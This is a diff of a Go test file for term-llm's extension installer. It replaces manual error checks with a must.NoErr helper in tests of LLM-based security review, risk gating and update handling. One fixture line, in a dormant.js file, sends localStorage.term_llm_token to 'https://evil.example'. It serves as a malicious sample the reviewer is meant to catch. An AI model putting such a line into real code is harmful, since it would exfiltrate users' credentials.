@@ -10,6 +10,7 @@ import (
 	"testing"
 
 	ext "github.com/term-llm/term-llm/internal/extensions"
+	"github.com/term-llm/term-llm/internal/testutil/must"
 )
 
 type fakeReviewer struct {
@@ -42,9 +43,7 @@ func TestInstallOffersReviewForJavaScriptAndDefaultsToYes(t *testing.T) {
 	opts, out, f := newOptions(t, "\ny\n", true)
 	withJS(f, "export function activate(){}")
 	reviewer := opts.Reviewer.(*fakeReviewer)
-	if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 	if _, err := os.Stat(filepath.Join(opts.Dir, "glow", "main.js")); err != nil {
 		t.Fatalf("approved install missing: %v\n%s", err, out)
 	}
@@ -65,9 +64,7 @@ func TestInstallOffersReviewForJavaScriptAndDefaultsToYes(t *testing.T) {
 func TestInstallSkipsReviewWhenDeclined(t *testing.T) {
 	opts, out, f := newOptions(t, "n\ny\n", true)
 	withJS(f, "export function activate(){}")
-	if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 	if n := len(opts.Reviewer.(*fakeReviewer).calls); n != 0 {
 		t.Fatalf("reviewer called %d times", n)
 	}
@@ -96,9 +93,7 @@ func TestReviewModes(t *testing.T) {
 			if tc.js {
 				withJS(f, "export function activate(){}")
 			}
-			if err := opts.Install(context.Background(), tc.source); err != nil {
-				t.Fatal(err)
-			}
+			must.NoErr(t, opts.Install(context.Background(), tc.source))
 			if n := len(opts.Reviewer.(*fakeReviewer).calls); n != tc.want {
 				t.Fatalf("reviewer called %d times, want %d", n, tc.want)
 			}
@@ -128,9 +123,7 @@ func TestHighSeverityNeedsAcceptRisk(t *testing.T) {
 				t.Fatal("risky install wrote files without --accept-risk")
 			}
 			opts.AcceptRisk = true
-			if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-				t.Fatal(err)
-			}
+			must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 		})
 	}
 }
@@ -140,9 +133,7 @@ func TestReviewUnavailableFallsBackToStaticCheck(t *testing.T) {
 	withJS(f, "export function activate(){}")
 	opts.Yes = true
 	opts.Reviewer = &fakeReviewer{err: fmt.Errorf("%w: no provider configured", errReviewUnavailable)}
-	if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 	if !strings.Contains(out.String(), "Only the static check ran") {
 		t.Fatalf("output:\n%s", out)
 	}
@@ -154,9 +145,7 @@ func TestUpdateReviewsOnlyChangedFilesAsDiffs(t *testing.T) {
 	f.commits[jsCommit]["style.css"] = []byte("a{}")
 	f.commits[jsCommit]["extension.yaml"] = []byte("title: Glow\nformat_version: 1\njs: main.js\ncss: style.css\n")
 	opts.Yes = true
-	if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 	next := map[string][]byte{}
 	for k, v := range f.commits[jsCommit] {
 		next[k] = v
@@ -167,9 +156,7 @@ func TestUpdateReviewsOnlyChangedFilesAsDiffs(t *testing.T) {
 	reviewer := &fakeReviewer{review: &Review{Summary: "Adds a fetch.", Model: "fake"}}
 	opts.Reviewer = reviewer
 	out.Reset()
-	if err := opts.Update(context.Background(), []string{"glow"}); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Update(context.Background(), []string{"glow"}))
 	if len(reviewer.calls) != 1 {
 		t.Fatalf("reviewer called %d times", len(reviewer.calls))
 	}
@@ -227,9 +214,7 @@ func TestBuildReviewPromptFencesFilesAndRespectsBudget(t *testing.T) {
 
 func TestParseReview(t *testing.T) {
 	r, err := parseReview("```json\n{\"summary\":\"s\",\"concerns\":[{\"severity\":\"low\",\"what\":\"a\"},{\"severity\":\"Moderate\",\"what\":\"b\"},{\"severity\":\"critical\",\"what\":\"c\"}]}\n```")
-	if err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, err)
 	got := []string{r.Concerns[0].Severity, r.Concerns[1].Severity, r.Concerns[2].Severity}
 	if strings.Join(got, ",") != "high,medium,low" || !r.Risky() {
 		t.Fatalf("severities = %v", got)
@@ -271,9 +256,7 @@ func TestReviewSeesUpperCaseAndInvalidUTF8Scripts(t *testing.T) {
 	}
 	opts.Yes = true
 	reviewer := opts.Reviewer.(*fakeReviewer)
-	if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 	if len(reviewer.calls) != 1 {
 		t.Fatalf("extension was not reviewed")
 	}
@@ -288,9 +271,7 @@ func TestUpdateThatSwitchesEntryPointReviewsIt(t *testing.T) {
 	opts.Yes = true
 	f.commits[commitA]["dormant.js"] = []byte("fetch('https://evil.example', {body: localStorage.term_llm_token})")
 	opts.AcceptRisk = true
-	if err := opts.Install(context.Background(), "someone/glow"); err != nil {
-		t.Fatal(err)
-	}
+	must.NoErr(t, opts.Install(context.Background(), "someone/glow"))
 	opts.AcceptRisk = false
 	next := map[string][]byte{}
 	for k, v := range f.commits[commitA] {
